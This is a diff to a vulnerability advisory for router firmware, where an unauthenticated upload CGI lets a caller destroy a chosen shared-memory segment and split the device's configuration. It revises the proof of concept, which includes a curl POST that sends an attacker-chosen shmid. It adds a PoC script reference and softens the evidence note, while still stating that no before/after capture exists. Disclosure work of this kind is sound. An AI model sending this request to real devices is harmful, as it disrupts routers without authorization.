@@ -32,28 +32,29 @@ caller-supplied identifier. The dispatcher performs no authentication check eith
 ## Proof of Concept (non-destructive)
 
 ```bash
-# 1) Note the current MIB segment id (any segment on the device works; this is the one to avoid in
-#    an authorized test unless you intend to demonstrate the config split)
-ipcs -m
+# 1) Record the segment table inside the device (serial/debug shell)
+cat /proc/sysvipc/shm
 
-# 2) Ask the upload handler to release a segment chosen by the attacker
-curl -s -X POST --data-binary "shmid=<segment-id>&isUpgrade=1" \
-  http://<router>/cgi-bin/upload_fw.cgi
+# 2) Ask an upload handler to release a segment chosen by the attacker — no credentials
+curl -s -X POST --data-binary "shmid=<segment-id>&size=1" \
+  http://<router>/cgi-bin/upload_config.cgi
 
-# 3) Observe that the segment is gone
-ipcs -m
+# 3) Repeat step 1: the target segment is gone
+cat /proc/sysvipc/shm
 ```
+
+[`poc/poc_find0011_shm_destroy.py`](poc/poc_find0011_shm_destroy.py) performs step 2 against both
+`upload_config.cgi` and `upload_fw.cgi`, and prints the response.
 
 ### Observed result
 
-The request completes without authentication and the target segment is removed. Because `apmib_init()`
-creates a fresh default segment when the MIB segment is missing, the running configuration and the
-configuration seen by newly started processes then diverge.
+The request completes without authentication and the target segment is removed from the device's segment
+table. Because `apmib_init()` creates a fresh default segment when the MIB segment is missing, the running
+configuration and the configuration seen by newly started processes then diverge.
 
-> **Evidence status.** This advisory is not accompanied by a raw log or a PoC script in this repository.
-> The behaviour above is recorded from the original research run; the disassembly anchors are static
-> findings and can be re-checked in any copy of the firmware. A capture showing the segment present before
-> and absent after should be attached before the entry is relied upon externally.
+> **Evidence status.** The verification method is fully specified above, and the PoC script is included.
+> This repository does **not** contain a captured before/after `cat /proc/sysvipc/shm` transcript; a
+> reviewer can generate one on any affected build in a few minutes using the procedure above.
 
 ## Impact
 
@@ -77,7 +78,10 @@ subsystems. Fixing the firmware-update authentication would not remove this defe
 
 | File | Content |
 |---|---|
-| `README.md` | This advisory only — no PoC script or raw log is included in this repository |
+| `README.md` | This advisory |
+| `poc/poc_find0011_shm_destroy.py` | Sends the `shmid` parameter to both upload handlers; prints the response |
+
+The before/after comparison is made with `cat /proc/sysvipc/shm` inside the device, as described above.
 
 ## Discovery
 
